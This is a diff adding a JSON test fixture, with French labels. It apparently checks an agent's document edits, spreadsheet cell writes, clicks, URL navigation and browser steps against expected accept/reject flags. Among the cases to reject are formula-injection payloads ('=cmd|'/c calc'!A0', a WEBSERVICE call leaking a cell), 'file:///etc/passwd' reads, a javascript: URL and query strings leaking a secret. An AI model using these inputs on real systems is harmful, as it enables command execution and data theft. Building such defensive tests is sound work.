@@ -1,0 +1,35 @@
+{
+  "document": {
+    "lignes": [{"n": 1, "style": "normal", "texte": "Reprise de forge"}, {"n": 2, "style": "normal", "texte": "Préparer"}, {"n": 3, "style": "normal", "texte": "Rôle : forge"}, {"n": 4, "style": "normal", "texte": "Durée : 2 h"}, {"n": 5, "style": "titre1", "texte": "Contrôler"}, {"n": 6, "style": "normal", "texte": ""}],
+    "cas": [
+      ["style posé, paragraphe vide et style déjà en place laissés", {"actions": [{"type": "style", "de": 1, "a": 1, "style": "titre"}, {"type": "style", "de": 5, "a": 6, "style": "titre1"}]}, ["style"], 0],
+      ["hors du document, style inconnu, plage à l'envers", {"actions": [{"type": "style", "de": 1, "a": 9, "style": "titre"}, {"type": "style", "de": 1, "a": 1, "style": "constructor"}, {"type": "style", "de": 3, "a": 2, "style": "puces"}, {"type": "remplacer", "n": 0, "texte": "x"}]}, [], 4],
+      ["action hors de la liste", {"actions": [{"type": "macro", "code": "x"}, {"type": "constructor", "n": 1}, "supprimer", null]}, [], 2],
+      ["tableau : ses paragraphes ne servent plus à autre chose", {"actions": [{"type": "style", "de": 3, "a": 4, "style": "puces"}, {"type": "tableau", "de": 3, "a": 4, "lignes": [["Champ", "Valeur"], ["Rôle", "forge"], ["Durée"]]}, {"type": "supprimer", "n": 4}]}, ["tableau"], 1],
+      ["texte identique : rien ; deux remplacements : le premier", {"actions": [{"type": "remplacer", "n": 2, "texte": "Préparer"}, {"type": "remplacer", "n": 1, "texte": "Reprise\nde la forge"}, {"type": "remplacer", "n": 1, "texte": "autre"}]}, ["remplacer"], 1],
+      ["accent : extrait présent seulement", {"actions": [{"type": "accent", "n": 4, "extrait": "2 h", "effet": "gras"}, {"type": "accent", "n": 4, "extrait": "3 h", "effet": "gras"}]}, ["accent"], 1],
+      ["insertion au début et nouveau tableau", {"actions": [{"type": "inserer", "apres": 0, "texte": "Avant", "style": "normal"}, {"type": "inserer_tableau", "apres": 6, "lignes": [["a", "b"]]}, {"type": "inserer", "apres": 7, "texte": "x", "style": "normal"}]}, ["inserer", "inserer_tableau"], 1],
+      ["supprimé une fois, plus touché ensuite", {"actions": [{"type": "accent", "n": 2, "extrait": "Prép", "effet": "gras"}, {"type": "supprimer", "n": 2}, {"type": "supprimer", "n": 2}]}, ["supprimer"], 2],
+      ["pas de liste d'actions", {"actions": "supprimer tout"}, [], 0]
+    ]
+  },
+  "cellules": [
+    ["C2", "C2", "=A2*B2", true], ["C2", "C40", "=A2*B2", true], ["C2", "", 12.5, true], ["$C$2", "C2", "-12,5 %", true], ["C2", "C2", "", true], ["C2", "C2", "voir https://hibou.lan", true], ["XFD1048576", "XFD1048576", "fin", true],
+    ["C2", "B2", "x", false], ["XFE1", "XFE1", "x", false], ["C0", "C0", "x", false], ["Feuil2!C2", "C2", "x", false], ["A1", "Z1000", 0, false], ["C2", "C2", true, false], ["C2", "C2", null, false],
+    ["C2", "C2", "=WEBSERVICE(\"http://a/\"&A1)", false], ["C2", "C2", "=IF(1;hyperlink (\"x\"))", false], ["C2", "C2", "=cmd|'/c calc'!A0", false], ["C2", "C2", "+cmd|'/c calc'!A0", false], ["C2", "C2", "@SUM(1)|x", false],
+    ["C2", "C2", "='[Paie.xlsx]Feuil1'!A1", false], ["C2", "C2", "='file:///etc/passwd'#$x.A1", false], ["C2", "C2", "=IF(A1=\"a|b\",1,2)", true], ["C2", "C2", "=SUM(Ventes[Total])", true]
+  ],
+  "clics": [
+    [{"genre": "lien", "nom": "Documentation", "href": "https://a.lan/docs"}, false], [{"genre": "lien", "nom": "Suite", "href": "https://a.lan/compte/delete?id=4"}, true], [{"genre": "lien", "nom": "Se déconnecter", "href": "https://a.lan/x"}, true],
+    [{"genre": "lien", "nom": "Suite", "href": "javascript:alert(1)"}, true], [{"genre": "bouton", "nom": "Suite", "anodin": false}, true], [{"genre": "bouton", "nom": "Plus de détails", "anodin": true}, false], [{"genre": "bouton", "nom": "Tout supprimer", "anodin": true}, true],
+    [{"genre": "case", "nom": "Afficher les fermés", "anodin": true}, false], [{"genre": "case", "nom": "J’accepte les conditions", "anodin": true}, true], [{"genre": "bouton", "nom": "Envoyé à Paul", "anodin": true}, true], [{"genre": "lien", "nom": "Pays de la Loire", "href": "https://a.lan/pays"}, false]
+  ],
+  "adresses": [
+    ["https://a.lan/docs", "va voir", true], ["https://a.lan/docs/#x", "va voir", true], ["https://a.lan/docs?d=secret", "va voir", false], ["https://b.lan/", "ouvre b.lan", true], ["https://b.lan/?d=secret", "ouvre b.lan", false], ["https://b.lan/x", "ouvre https://b.lan/x.", true], ["https://a.lan/logout", "va voir", false]
+  ],
+  "elements": [{"n": 1, "genre": "lien", "nom": "Docs", "href": "https://a.lan/docs"}, {"n": 2, "genre": "champ", "nom": "Nom"}, {"n": 3, "genre": "liste", "nom": "Pays", "choix": ["France", "Belgique"]}, {"n": 4, "genre": "bouton", "nom": "Envoyer"}, {"n": 5, "genre": "lien", "nom": "Quitter", "href": "https://a.lan/logout"}],
+  "pas": [
+    [{"type": "cliquer", "n": 4}, true], [{"type": "cliquer", "n": 2}, false], [{"type": "cliquer", "n": 9}, false], [{"type": "remplir", "n": 2, "texte": "Alice"}, true], [{"type": "remplir", "n": 4, "texte": "x"}, false], [{"type": "choisir", "n": 3, "choix": "France"}, true], [{"type": "choisir", "n": 3, "choix": "Suisse"}, false],
+    [{"type": "ouvrir", "url": "https://b.lan/"}, true], [{"type": "ouvrir", "url": "file:///etc/passwd"}, false], [{"type": "ouvrir", "url": "https://moi:x@b.lan/"}, false], [{"type": "executer", "code": "x"}, false], [{"type": "fini", "reponse": "ok"}, true]
+  ]
+}
